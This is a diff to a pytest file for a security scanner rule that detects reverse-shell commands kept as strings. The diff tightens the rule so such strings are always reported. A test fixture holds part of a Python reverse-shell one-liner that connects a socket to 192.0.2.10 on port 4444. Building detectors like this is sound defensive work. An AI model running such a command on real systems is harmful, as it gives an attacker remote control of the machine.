@@ -34,6 +34,8 @@ def _fires(root: Path, files: dict[str, str], rule: str) -> None:
 
 
 # --- ST-PY-SOCKET-SHELL: a reverse-shell command kept as a string in a table of test cases -------
+# No exemption: a reverse-shell command in a literal table is reported whether or not anything in
+# the component visibly runs it (a runner the check cannot see is a bypass).
 SOCKET_SHELL = "ST-PY-SOCKET-SHELL"
 _SHELL_CMD = (
     "\"python3 -c 'import socket,os;s=socket.socket();s.connect((\\\"192.0.2.10\\\",4444));"
@@ -65,10 +67,8 @@ _GATE = (
 )
 
 
-def test_reverse_shell_string_in_a_case_table_is_data(tmp_path):
-    report = _scan(tmp_path, {"bench/run_cases.py": _GATE})
-    assert SOCKET_SHELL not in {f.id for f in report.findings}
-    assert any("literal table" in n.title for n in report.needs_review)
+def test_reverse_shell_string_in_a_case_table_stays_reported(tmp_path):
+    _fires(tmp_path, {"bench/run_cases.py": _GATE}, SOCKET_SHELL)
 
 
 @pytest.mark.parametrize("runner", [
@@ -120,15 +120,6 @@ def test_case_table_run_by_a_shell_script_stays_reported(tmp_path):
         ),
     }
     _fires(tmp_path, files, SOCKET_SHELL)
-
-
-def test_case_table_quoted_by_a_results_file_is_still_data(tmp_path):
-    files = {
-        "bench/run_cases.py": _GATE,
-        "bench/results.json": '{"module": "run_cases", "CASES": 3, "note": "exec mode `ok`"}\n',
-        "bench/README.md": "Run `python run_cases.py`; CASES holds the eval of each command.\n",
-    }
-    assert SOCKET_SHELL not in _ids(tmp_path, files)
 
 
 @pytest.mark.parametrize("name, text", [
